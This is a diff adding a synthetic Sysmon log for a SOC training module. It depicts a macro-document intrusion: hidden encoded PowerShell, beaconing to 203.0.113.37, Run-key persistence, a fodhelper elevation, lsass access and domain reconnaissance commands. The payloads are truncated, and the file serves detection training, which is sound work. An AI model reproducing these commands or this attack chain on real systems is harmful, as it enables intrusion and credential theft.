@@ -1,0 +1,66 @@
+# SYNTHETIC Sysmon (Operational) sample — generated for SOC-200 Module 01. NOT a real capture.
+# Format resembles Sysmon v15.15 rendered messages. Host: WS01 (10.10.10.21). All times UTC.
+# Fields trimmed to what matters for triage. EID = Sysmon Event ID.
+
+EID=1  UTC=2025-11-03T09:14:03Z  ProcessCreate
+  Image=C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE  PID=4120
+  ParentImage=C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE  ParentPID=3880
+  CommandLine="WINWORD.EXE /n C:\Users\jmorris\AppData\Local\Temp\Invoice_Oct.docm"
+  User=CORP\jmorris  IntegrityLevel=Medium
+
+EID=1  UTC=2025-11-03T09:14:07Z  ProcessCreate
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=5544
+  ParentImage=C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE  ParentPID=4120
+  CommandLine="powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA..."
+  User=CORP\jmorris  IntegrityLevel=Medium
+
+EID=3  UTC=2025-11-03T09:14:09Z  NetworkConnect
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=5544
+  Protocol=tcp  Initiated=true
+  SourceIp=10.10.10.21  SourcePort=51002  DestinationIp=203.0.113.37  DestinationPort=443
+
+EID=11 UTC=2025-11-03T09:14:12Z  FileCreate
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=5544
+  TargetFilename=C:\Users\jmorris\AppData\Roaming\svchost\updater.ps1
+
+EID=13 UTC=2025-11-03T09:15:20Z  RegistryValueSet
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=5544
+  TargetObject=HKU\S-1-5-21-..-1104\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveUpdate
+  Details="wscript.exe C:\Users\jmorris\AppData\Roaming\svchost\run.vbs"
+
+EID=1  UTC=2025-11-03T09:18:44Z  ProcessCreate
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=6002
+  ParentImage=C:\Windows\System32\fodhelper.exe  ParentPID=5970
+  CommandLine="powershell.exe -nop -w hidden -c IEX(...)"
+  User=CORP\jmorris  IntegrityLevel=High
+
+EID=10 UTC=2025-11-03T09:19:50Z  ProcessAccess
+  SourceImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  SourcePID=6002
+  TargetImage=C:\Windows\System32\lsass.exe  TargetPID=712
+  GrantedAccess=0x1410  CallTrace=UNKNOWN(powershell)->ntdll.dll+...
+
+EID=1  UTC=2025-11-03T09:21:02Z  ProcessCreate
+  Image=C:\Windows\System32\whoami.exe  PID=6110
+  ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  ParentPID=6002
+  CommandLine="whoami /all"  User=CORP\jmorris  IntegrityLevel=High
+
+EID=1  UTC=2025-11-03T09:21:05Z  ProcessCreate
+  Image=C:\Windows\System32\net.exe  PID=6128
+  ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  ParentPID=6002
+  CommandLine="net group \"Domain Admins\" /domain"  User=CORP\jmorris  IntegrityLevel=High
+
+EID=1  UTC=2025-11-03T09:21:09Z  ProcessCreate
+  Image=C:\Windows\System32\nltest.exe  PID=6140
+  ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  ParentPID=6002
+  CommandLine="nltest /domain_trusts /all_trusts"  User=CORP\jmorris  IntegrityLevel=High
+
+EID=3  UTC=2025-11-03T09:25:41Z  NetworkConnect
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=6002
+  Protocol=tcp  Initiated=true
+  SourceIp=10.10.10.21  SourcePort=51119  DestinationIp=10.10.10.40  DestinationPort=445
+
+# --- recurring outbound to 203.0.113.37:443 after initial foothold (beacon) ---
+EID=3  UTC=2025-11-03T09:16:10Z  NetworkConnect  Image=...\powershell.exe PID=5544  DestinationIp=203.0.113.37 DestinationPort=443  SentBytes=312
+EID=3  UTC=2025-11-03T09:17:11Z  NetworkConnect  Image=...\powershell.exe PID=5544  DestinationIp=203.0.113.37 DestinationPort=443  SentBytes=318
+EID=3  UTC=2025-11-03T09:18:09Z  NetworkConnect  Image=...\powershell.exe PID=5544  DestinationIp=203.0.113.37 DestinationPort=443  SentBytes=305
+EID=3  UTC=2025-11-03T09:19:12Z  NetworkConnect  Image=...\powershell.exe PID=5544  DestinationIp=203.0.113.37 DestinationPort=443  SentBytes=320
